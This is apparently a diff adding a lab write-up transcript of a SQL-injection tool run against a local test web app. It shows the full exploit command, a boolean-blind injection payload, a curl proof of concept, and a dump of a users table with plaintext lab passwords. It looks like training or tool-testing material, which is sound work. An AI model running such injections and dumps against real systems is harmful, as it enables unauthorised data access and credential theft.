@@ -1,0 +1,51 @@
+$ sqlex -u 'http://127.0.0.1:8000/mysql/product?id=1' -t B -b --flush-session --threads 8 --banner --current-user --current-db --hostname --dbs -D shop --tables -T users --columns --dump --output-json '/mnt/Data/0x00-{OnGoingJobs}/0x000 {Jobs}/0x01-{ Freelancing }/0x009 { hacking tools }/sqlex/lab-writeup/transcripts/LAB-01-findings.jsonl' --report '/mnt/Data/0x00-{OnGoingJobs}/0x000 {Jobs}/0x01-{ Freelancing }/0x009 { hacking tools }/sqlex/lab-writeup/transcripts/LAB-01-report.md'
+
+[INFO] testing 'GET' parameter 'id'
+[SUCCESS] 'id' is vulnerable
+  Backend  : MySQL
+  Technique: boolean-based blind
+  Title    : AND boolean-based blind - WHERE or HAVING clause
+  Payload  :  AND 03756=3756
+  Evidence : true/false pair differentiated by Content Length, Page Ratio; 5 independent arithmetic conditions reproduced the split
+
+[POC] curl -sS -k -i 'http://127.0.0.1:8000/mysql/product?id=1%20AND%2003756%3D3756'
+
+[INFO] finding appended to /mnt/Data/0x00-{OnGoingJobs}/0x000 {Jobs}/0x01-{ Freelancing }/0x009 { hacking tools }/sqlex/lab-writeup/transcripts/LAB-01-findings.jsonl
+[INFO] markdown report written to /mnt/Data/0x00-{OnGoingJobs}/0x000 {Jobs}/0x01-{ Freelancing }/0x009 { hacking tools }/sqlex/lab-writeup/transcripts/LAB-01-report.md
+[INFO] banner: '8.4.11'
+[INFO] current user: 'root@%'
+[INFO] current database: 'shop'
+[INFO] hostname: 'e8eb30d34fbf'
+[INFO] available databases:
+  [1] mysql
+  [2] information_schema
+  [3] performance_schema
+  [4] sys
+  [5] shop
+  [6] legacy_hr
+[INFO] database 'shop' tables:
+  [1] products
+  [2] profiles
+  [3] users
+[INFO] table 'shop.users' columns:
+  [1] email
+  [2] id
+  [3] password
+  [4] role
+  [5] username
+
+[INFO] dumping table 'shop.users' (4 rows)
+
++-------------------+----+-------------------+-------+---------------+
+| email             | id | password          | role  | username      |
++-------------------+----+-------------------+-------+---------------+
+| admin@shop.local  | 1  | s3cr3t_adm1n_p4ss | admin | administrator |
+| carlos@shop.local | 3  | montoya           | user  | carlos        |
+| null@shop.local   | 4  | g0ph3r_r0cks      | user  | nullneun      |
+| wiener@shop.local | 2  | peter             | user  | wiener        |
++-------------------+----+-------------------+-------+---------------+
+[INFO] data saved to CSV under session directory
+
+[STATS] 2485 requests in 11.6s
+
+[exit=0] [wall=11.6s]
